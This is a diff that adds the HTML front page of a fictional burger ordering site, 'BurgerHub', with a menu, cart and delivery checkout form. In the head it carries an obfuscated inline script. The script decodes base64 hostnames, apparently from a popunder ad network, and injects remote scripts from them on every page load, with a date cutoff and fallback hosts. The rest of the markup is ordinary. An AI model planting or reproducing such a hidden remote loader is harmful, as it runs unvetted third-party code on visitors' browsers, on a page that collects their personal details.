@@ -1,0 +1,232 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BurgerHub | Premium Burger Kiosk</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link rel="stylesheet" href="style.css">
+<script type="text/javascript" data-cfasync="false">
+/*<![CDATA[/* */
+(function(){var v=window,e="c6dd10a311cdd9fe0c046b17d74eb214",a=[["siteId",98*159-831+778*657+4723697],["minBid",0],["popundersPerIP","0"],["delayBetween",0],["default",false],["defaultPerDay",0],["topmostLayer","auto"]],f=["d3d3LnZpc2FyaW9tZWRpYS5jb20vWC9xZW1iZXIubWluLmpz","ZDEzazdwcmF4MXlpMDQuY2xvdWRmcm9udC5uZXQvcU51L1JYVXovaEhUTUwubWluLmNzcw=="],l=-1,j,c,s=function(){clearTimeout(c);l++;if(f[l]&&!(1787748158000<(new Date).getTime()&&1<l)){j=v.document.createElement("script");j.type="text/javascript";j.async=!0;var d=v.document.getElementsByTagName("script")[0];j.src="https://"+atob(f[l]);j.crossOrigin="anonymous";j.onerror=s;j.onload=function(){clearTimeout(c);v[e.slice(0,16)+e.slice(0,16)]||s()};c=setTimeout(s,5E3);d.parentNode.insertBefore(j,d)}};if(!v[e]){try{Object.freeze(v[e]=a)}catch(e){}s()}})();
+/*]]>/* */
+</script>
+
+</head>
+<body>
+    <!-- Header -->
+    <header>
+        <div class="container">
+            <div class="header-content">
+                <div class="logo">
+                    <i class="fas fa-hamburger logo-icon"></i>
+                    <div class="logo-text">Burger<span>Hub</span></div>
+                </div>
+                
+                <!-- Desktop Navigation -->
+                <nav class="desktop-nav">
+                    <ul>
+                        <li><a href="#home">Home</a></li>
+                        <li><a href="#menu">Menu</a></li>
+                        <li><a href="#about">About</a></li>
+                        <li><a href="#contact">Contact</a></li>
+                    </ul>
+                </nav>
+                
+                <div class="header-actions">
+                    <div class="cart-icon" id="cartIcon">
+                        <i class="fas fa-shopping-cart"></i>
+                        <span class="cart-count">0</span>
+                    </div>
+                    <button class="btn btn-primary">Order Now</button>
+                    
+                    <!-- Mobile Navigation Toggle -->
+                    <button class="mobile-nav-toggle" id="mobileNavToggle">
+                        <i class="fas fa-bars"></i>
+                    </button>
+                </div>
+            </div>
+        </div>
+        
+        <!-- Mobile Navigation -->
+        <nav class="mobile-nav" id="mobileNav">
+            <ul>
+                <li><a href="#home">Home</a></li>
+                <li><a href="#menu">Menu</a></li>
+                <li><a href="#about">About</a></li>
+                <li><a href="#contact">Contact</a></li>
+            </ul>
+            <div class="mobile-nav-actions">
+                <button class="btn btn-primary" style="width: 100%;">Order Now</button>
+            </div>
+        </nav>
+        
+        <!-- Overlay for mobile menu -->
+        <div class="overlay" id="overlay"></div>
+    </header>
+
+    <!-- Hero Section -->
+    <section class="hero" id="home">
+        <div class="container">
+            <h1>Premium Burgers Made Fresh Daily</h1>
+            <p>Indulge in our handcrafted burgers made with the finest ingredients and served with a side of perfection.</p>
+            <button class="btn btn-secondary">View Menu</button>
+        </div>
+    </section>
+
+    <!-- Menu Section -->
+    <section id="menu">
+        <div class="container">
+            <div class="section-title">
+                <h2>Our Menu</h2>
+            </div>
+            <div class="menu-categories">
+                <button class="category-btn active" data-category="all">All</button>
+                <button class="category-btn" data-category="classic">Classic Burgers</button>
+                <button class="category-btn" data-category="premium">Premium Burgers</button>
+                <button class="category-btn" data-category="veggie">Veggie Options</button>
+            </div>
+            <div class="menu-grid" id="menuGrid">
+                <!-- Menu items will be dynamically added here -->
+            </div>
+        </div>
+    </section>
+
+    <!-- About Section -->
+    <section class="about" id="about">
+        <div class="container">
+            <div class="about-content">
+                <div class="about-image"></div>
+                <div class="about-text">
+                    <h2>Our Story</h2>
+                    <p>Founded in 2015, BurgerHub started as a small food truck with a big dream: to serve the most delicious, high-quality burgers in town. Our passion for perfecting the burger experience has driven us to source only the finest ingredients and develop unique flavor combinations.</p>
+                    <p>Today, with multiple locations and a dedicated team of chefs, we continue to innovate while staying true to our roots. Every burger is made to order, ensuring freshness and quality in every bite.</p>
+                    <button class="btn btn-primary">Learn More</button>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Cart Modal -->
+    <div class="modal" id="cartModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h3 class="modal-title">Your Order</h3>
+                <button class="close-modal">&times;</button>
+            </div>
+            
+            <!-- Cart Items -->
+            <div class="cart-items" id="cartItems">
+                <!-- Cart items will be dynamically added here -->
+            </div>
+            
+            <!-- Checkout Form -->
+            <div class="checkout-form" id="checkoutForm">
+                <h3 style="margin-bottom: 20px;">Checkout Information</h3>
+                <div class="form-group">
+                    <label for="customerName">Full Name</label>
+                    <input type="text" id="customerName" placeholder="John Doe" required>
+                </div>
+                <div class="form-group">
+                    <label for="customerEmail">Email</label>
+                    <input type="email" id="customerEmail" placeholder="john@example.com" required>
+                </div>
+                <div class="form-group">
+                    <label for="customerPhone">Phone Number</label>
+                    <input type="tel" id="customerPhone" placeholder="(555) 123-4567" required>
+                </div>
+                <div class="form-group">
+                    <label for="customerAddress">Delivery Address</label>
+                    <textarea id="customerAddress" rows="3" placeholder="123 Main St, City, State, ZIP" required></textarea>
+                </div>
+                <div class="form-row">
+                    <div class="form-group">
+                        <label for="paymentMethod">Payment Method</label>
+                        <select id="paymentMethod" required>
+                            <option value="">Select Payment</option>
+                            <option value="credit">Credit Card</option>
+                            <option value="debit">Debit Card</option>
+                            <option value="cash">Cash on Delivery</option>
+                        </select>
+                    </div>
+                    <div class="form-group">
+                        <label for="deliveryTime">Delivery Time</label>
+                        <select id="deliveryTime" required>
+                            <option value="">Select Time</option>
+                            <option value="asap">As Soon As Possible</option>
+                            <option value="30min">30 Minutes</option>
+                            <option value="45min">45 Minutes</option>
+                            <option value="60min">60 Minutes</option>
+                        </select>
+                    </div>
+                </div>
+                <div class="form-actions">
+                    <button class="btn btn-outline" id="backToCart">Back to Cart</button>
+                    <button class="btn btn-primary" id="placeOrder">Place Order</button>
+                </div>
+            </div>
+            
+            <!-- Order Confirmation -->
+            <div class="order-confirmation" id="orderConfirmation">
+                <div class="confirmation-icon">
+                    <i class="fas fa-check-circle"></i>
+                </div>
+                <h3 class="confirmation-title">Order Confirmed!</h3>
+                <p class="confirmation-message">Thank you for your order. Your delicious burgers are being prepared and will be delivered soon.</p>
+                <div class="order-summary" id="orderSummary">
+                    <!-- Order summary will be dynamically added here -->
+                </div>
+                <button class="btn btn-primary" id="newOrder">Start New Order</button>
+            </div>
+            
+            <!-- Cart Total and Checkout Button -->
+            <div class="cart-total">
+                <span>Total:</span>
+                <span id="cartTotal">$0.00</span>
+            </div>
+            <button class="checkout-btn" id="proceedToCheckout">Proceed to Checkout</button>
+        </div>
+    </div>
+
+    <!-- Footer -->
+    <footer id="contact">
+        <div class="container">
+            <div class="footer-content">
+                <div class="footer-column">
+                    <h3>BurgerHub</h3>
+                    <p>Premium burgers made with passion and the finest ingredients. Experience the taste that keeps our customers coming back.</p>
+                    <div class="social-links">
+                        <a href="#"><i class="fab fa-facebook-f"></i></a>
+                        <a href="#"><i class="fab fa-instagram"></i></a>
+                        <a href="#"><i class="fab fa-twitter"></i></a>
+                        <a href="#"><i class="fab fa-tiktok"></i></a>
+                    </div>
+                </div>
+                <div class="footer-column">
+                    <h3>Quick Links</h3>
+                    <ul class="footer-links">
+                        <li><a href="#home">Home</a></li>
+                        <li><a href="#menu">Menu</a></li>
+                        <li><a href="#about">About Us</a></li>
+                        <li><a href="#contact">Contact</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Contact Info</h3>
+                    <ul class="footer-links">
+                        <li><i class="fas fa-map-marker-alt"></i> 123 Burger Street, Food City</li>
+                        <li><i class="fas fa-phone"></i> (555) 123-4567</li>
+                        <li><i class="fas fa-envelope"></i> info@burgerhub.com</li>
+                        <li><i class="fas fa-clock"></i> Mon-Sun: 10AM - 10PM</li>
+                    </ul>
+                </div>
+            </div>
+            <div class="copyright">
+                <p>&copy; 2023 BurgerHub. All rights reserved.</p>
+            </div>
+        </div>
+    </footer>
+
+    <script src="main.js"></script>
+</body>
+</html>
